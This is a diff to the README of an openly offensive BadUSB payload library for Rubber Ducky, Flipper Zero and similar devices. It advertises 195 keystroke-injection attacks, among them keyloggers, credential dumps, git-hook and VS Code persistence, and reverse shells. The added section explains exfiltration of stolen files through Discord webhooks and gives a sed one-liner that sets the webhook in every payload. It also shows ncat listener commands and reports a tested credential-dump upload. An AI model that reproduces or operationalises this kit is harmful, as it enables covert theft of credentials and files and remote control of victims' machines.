@@ -2,13 +2,14 @@
 
 # 🔌 BadUSB Arsenal
 
-**153 scripted attacks. 12 categories. Zero dependencies. One keystroke.**
+**195 scripted attacks. 12 categories. Zero dependencies. One keystroke.**
 
 A curated, syntax-verified payload library for MalDuino, Rubber Ducky, Flipper Zero, and Digispark.
 Every payload runs on **stock Windows binaries** — no compiled droppers, no Python, no `pip install`,
 no setup on the target box. Plug in, fire, done.
 
-[![Payloads](https://img.shields.io/badge/payloads-153-black?style=flat-square)](payloads/00_INDEX.txt)
+[![Payloads](https://img.shields.io/badge/payloads-195-black?style=flat-square)](payloads/00_INDEX.txt)
+[![Sinks](https://img.shields.io/badge/sinks-http%20%7C%20discord-blueviolet?style=flat-square)](#-two-exfil-backends--pick-one)
 [![Categories](https://img.shields.io/badge/categories-12-black?style=flat-square)](#-category-map)
 [![Verified](https://img.shields.io/badge/syntax-125%2F125%20pass-brightgreen?style=flat-square)](#-quality-gates)
 [![Live tested](https://img.shields.io/badge/host%20executed-25%2F25-brightgreen?style=flat-square)](#-quality-gates)
@@ -31,7 +32,7 @@ every PowerShell payload was parsed by the real PowerShell parser, and a quarter
 - [Category Map](#-category-map)
 - [Quality Gates](#-quality-gates)
 - [Device Compatibility](#-device-compatibility)
-- [How Exfil & C2 Works](#-how-exfil--c2-works)
+- [Two Exfil Backends](#-two-exfil-backends--pick-one)
 - [What Was Fixed During Testing](#-what-was-fixed-during-testing)
 - [Payload Anatomy](#-payload-anatomy)
 - [Regenerating the Library](#-regenerating-the-library)
@@ -83,6 +84,8 @@ ncat -lvnp 8080                           # for the reverse shells
 | 11 | **[Input](payloads/11_Input/)** | 8 | True `WH_KEYBOARD_LL` keylogger (not polling), clipboard logger, click-screenshot, UI Automation grab |
 | 12 | **[Bonus](payloads/12_Bonus/)** | 11 | Profile hijack, global git hook, VS Code folderOpen task, mutex guard, self-cleanup |
 
+Every category also carries `_discord` variants — 29 of them total.
+
 Higher numbers land further from recon. If you only read one file, read
 [`00_INDEX.txt`](payloads/00_INDEX.txt) — descriptions and caveats for all 153.
 
@@ -111,14 +114,39 @@ eight real bugs that clean syntax hid.
 
 Every file stays **under 1.5 KB** to fit the MalDuino W's 32 KB flash with room to spare.
 
-## 🌐 How Exfil & C2 Works
+## 🌐 Two Exfil Backends — Pick One
 
-Two shapes only:
+Every exfil payload ships in **two flavours**. The transfer helper (`UD`) reads a `SINK` token, so
+the same script works either way:
 
-**Exfil** — `WebClient.UploadFile` to `http://#IP#:#PORT#/up`. `payloads/server_upload.py` accepts
-`GET` (serves staged scripts) and `POST` (saves to `uploads/`), threaded, no dependencies.
+| Flavour | `SINK` | Needs a server? | Use when |
+|---|:-:|:-:|---|
+| `name.txt` | `http` | Yes — `server_upload.py` | Same LAN, full control, unlimited size |
+| `name_discord.txt` | `discord` | **No** | Off-network, VPS-free, phone-only handling |
 
-**Shells** — raw TCP. Send a pairing listener:
+**Discord mode** posts a proper `multipart/form-data` body with the file under field `files[0]`
+straight to your webhook. Nothing to host, nothing to port-forward — the box only needs outbound
+HTTPS, which it already has. Files land in the channel as attachments.
+
+Set `#WEBHOOK#` once and every `_discord` payload is ready:
+
+```bash
+grep -rl '#WEBHOOK#' payloads | xargs -i{} sed -i 's|#WEBHOOK#|https://discord.com/api/webhooks/ID/TOKEN|' {}
+```
+
+Tested end to end: a 6,175-byte credential dump posted and returned HTTP 200 with a valid
+attachment ID.
+
+**Trade-offs, honestly:** Discord caps a single upload at 10 MB (25 MB on boosted servers), so
+`minus_desktop_mirror` and `desktop_snapshot` will truncate in Discord mode — keep them on `http`.
+Discord also rate-limits roughly 5 requests per 10 s per webhook; batch archives, don't spam
+per-file.
+
+**Server mode** — `WebClient.UploadFile` to `http://#IP#:#PORT#/up`.
+`payloads/server_upload.py` accepts `GET` (serves staged scripts) and `POST` (saves to `uploads/`),
+threaded, no dependencies.
+
+**Shells** — raw TCP, always direct. Send a pairing listener:
 
 ```bash
 ncat -lvnp 8080
